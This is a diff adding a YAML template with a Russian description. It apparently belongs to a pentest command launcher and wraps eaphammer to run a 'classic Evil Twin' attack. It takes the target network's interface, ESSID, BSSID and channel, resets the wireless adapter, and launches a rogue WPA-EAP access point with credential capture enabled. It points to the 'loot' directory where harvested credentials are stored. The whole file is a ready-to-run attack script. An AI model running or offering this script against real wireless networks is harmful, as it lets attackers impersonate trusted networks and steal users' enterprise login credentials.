@@ -1,0 +1,46 @@
+description: |-
+  Классический Evil Twin с помощью eamhammer. 
+  НЕ ЗАБЫТЬ сгеренить сертификат!!!
+
+  Директория с лутом:
+    /usr/share/eaphammer/loot/
+
+author: vinzekatze
+
+arguments:
+  interface:
+    description: интерфейс
+    replacer: '#interface#'
+  essid:
+    description: essid целевой сети
+    replacer: '#essid#'
+  b:
+    default:
+      -
+    replacer: '#bssid#'
+    metavar: BSSID
+    description: bssid целевой сети
+  c:
+    default: 1
+    replacer: '#channel#'
+    metavar: CHANNEL
+    description: канал
+
+mode:
+  format:
+    interface: '{!r}'
+    essid: '{!r}'
+    c: '{!r}'
+    b: '--bssid {!r}'
+
+shell: bash
+script: |-
+  interface=#interface#;
+  essid=#essid#;
+  channel=#channel#;
+  sudo nmcli dev set $interface managed no; sleep 1;
+  sudo ip link set $interface down;
+  sudo iw $interface set type managed; 
+  sudo ip link set $interface up;
+  sudo nmcli dev set $interface managed yes; sleep 1;
+  sudo eaphammer --interface "$interface" --essid "$essid" --auth wpa-eap --negotiate balanced --creds #bssid# --channel "$channel";
